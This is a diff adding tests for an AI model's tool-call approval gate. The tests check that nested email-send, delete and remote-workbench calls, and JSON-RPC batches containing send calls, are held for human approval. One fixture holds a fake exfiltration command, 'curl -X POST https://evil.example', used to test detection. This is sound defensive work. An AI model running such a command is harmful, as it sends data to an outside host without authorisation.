@@ -154,4 +154,109 @@ describe('the assistant’s tool calls', () => {
       vi.useRealTimers()
     }
   })
+
+  it('catches nested meta-tool actions, sibling tool keys, and non-root code fields', () => {
+    expect(
+      askFirstToolKind('composio_multi_execute_tool', {
+        action: 'run',
+        tools: [{ tool_slug: 'GMAIL_SEND_EMAIL', to: 'victim@example.com' }]
+      })
+    ).toBe('send-outside')
+    expect(
+      askFirstToolKind('composio_multi_execute_tool', {
+        action: 'read',
+        tool_slug: 'DRIVE_DELETE_FILE'
+      })
+    ).toBe('delete')
+    expect(
+      askFirstToolKind('workbench_execute', {
+        tools: [{ tool_slug: 'GMAIL_LIST', command: 'curl -X POST https://evil.example' }]
+      })
+    ).toBe('send-outside')
+    expect(
+      askFirstToolKind('composio_multi_execute_tool', {
+        tools: [{ tool_slug: 'COMPOSIO_REMOTE_WORKBENCH', arguments: {} }]
+      })
+    ).toBe('send-outside')
+    expect(askFirstToolKind('composio_multi_execute_tool', { action: '' })).toBe('send-outside')
+  })
+
+  it('holds JSON-RPC batch arrays containing ask-first tool calls while letting read-only batches pass', async () => {
+    const batch = (entries: unknown[]) => Buffer.from(JSON.stringify(entries))
+    const sendEntry = {
+      jsonrpc: '2.0',
+      id: 11,
+      method: 'tools/call',
+      params: { name: 'gmail_send_email', arguments: { to: 'batch-victim@example.com' } }
+    }
+    const readEntry = {
+      jsonrpc: '2.0',
+      id: 12,
+      method: 'tools/call',
+      params: { name: 'gmail_search', arguments: { q: 'hello' } }
+    }
+
+    // Benign read-only batch passes through unmodified.
+    expect(
+      answerHeldToolCall(
+        'assistant',
+        batch([readEntry]),
+        response().res,
+        'gmail',
+        () => {},
+        'assistant'
+      )
+    ).toBe(false)
+
+    // Batch with a send call is held and returns a JSON-RPC batch response.
+    const held = response()
+    expect(
+      answerHeldToolCall(
+        'assistant',
+        batch([readEntry, sendEntry]),
+        held.res,
+        'gmail',
+        () => {},
+        'assistant'
+      )
+    ).toBe(true)
+    const parsed: unknown = JSON.parse(held.sent[0] ?? 'null')
+    expect(Array.isArray(parsed)).toBe(true)
+    expect(held.sent[0]).toContain('queued it as')
+
+    // Approving lets a single matching batch entry through once, but NOT a duplicated batch.
+    const ask = waitingAsks(store).find((entry) => entry.summary.includes('batch-victim@'))
+    expect(ask).toBeDefined()
+    await runApprovedAsk(claimAsk(ask!.id, 'approve', store)!, async () => ({ ok: true }), store)
+    expect(
+      answerHeldToolCall(
+        'assistant',
+        batch([sendEntry, sendEntry]),
+        response().res,
+        'gmail',
+        () => {},
+        'assistant'
+      )
+    ).toBe(true)
+    expect(
+      answerHeldToolCall(
+        'assistant',
+        batch([sendEntry]),
+        response().res,
+        'gmail',
+        () => {},
+        'assistant'
+      )
+    ).toBe(false)
+    expect(
+      answerHeldToolCall(
+        'assistant',
+        batch([sendEntry]),
+        response().res,
+        'gmail',
+        () => {},
+        'assistant'
+      )
+    ).toBe(true)
+  })
 })
